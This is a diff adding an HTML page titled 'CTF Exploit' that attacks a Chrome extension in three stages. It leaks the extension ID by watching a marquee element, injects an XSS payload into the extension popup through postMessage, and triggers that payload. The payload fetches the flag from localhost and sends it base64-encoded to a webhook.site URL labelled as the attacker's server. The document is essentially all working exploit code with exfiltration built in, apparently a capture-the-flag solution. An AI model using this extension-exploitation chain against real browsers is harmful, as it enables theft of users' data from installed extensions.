@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CTF Exploit</title>
+</head>
+<body>
+    <h1>Stage 1: Leaking Extension ID...</h1>
+    <marquee id="leaky_tag"></marquee>
+
+    <script>
+        // Replace this with the URL of your listening server (e.g., ngrok, VPS)
+        const ATTACKER_SERVER_URL = "https://webhook.site/40091fc8-f107-453c-af06-4e60a3a6d23f";
+
+        // Stage 1: Use a MutationObserver to detect when the content script acts
+        const observer = new MutationObserver((mutationsList, obs) => {
+            const leakyImg = document.getElementById('leaky_tag').querySelector('img');
+            if (leakyImg) {
+                try {
+                    const imgSrc = leakyImg.src; // "chrome-extension://<ID>/no_entry.png"
+                    const extensionId = new URL(imgSrc).hostname;
+                    console.log("SUCCESS: Leaked Extension ID:", extensionId);
+                    
+                    // ID leaked, disconnect observer and start stage 2
+                    obs.disconnect();
+                    exploit(extensionId);
+                } catch (e) {
+                    console.error("Failed to parse extension ID:", e);
+                }
+            }
+        });
+
+        observer.observe(document.getElementById('leaky_tag'), { childList: true });
+
+        // Stage 2: Use the leaked ID to set the payload and trigger it
+        function exploit(extensionId) {
+            document.querySelector('h1').innerText = "Stage 2: Setting payload...";
+            const popupUrl = `chrome-extension://${extensionId}/popup.html`;
+            
+            const iframe = document.createElement('iframe');
+            iframe.src = popupUrl;
+            iframe.style.display = "none";
+            document.body.appendChild(iframe);
+
+            iframe.onload = () => {
+                console.log("Iframe loaded. Sending malicious payload via postMessage.");
+                
+                // This payload fetches the flag and sends it to your server
+                const payload = `<img src=x onerror="fetch('http://localhost:1337').then(r=>r.text()).then(f=>fetch('${ATTACKER_SERVER_URL}/?flag=' + btoa(f)))">`;
+
+                iframe.contentWindow.postMessage({
+                    type: "SET",
+                    replacementString: payload
+                }, "*");
+
+                // Allow a moment for chrome.storage to update before triggering the payload
+                setTimeout(triggerPayload, 500);
+            };
+        }
+        
+        function triggerPayload() {
+            document.querySelector('h1').innerText = "Stage 3: Triggering payload. Check your listener!";
+            console.log("Triggering replacement with malicious payload.");
+
+            // This new tag will be replaced by the malicious payload, executing it
+            const exploitTag = document.createElement('marquee');
+            document.body.appendChild(exploitTag);
+        }
+    </script>
+</body>
+</html>
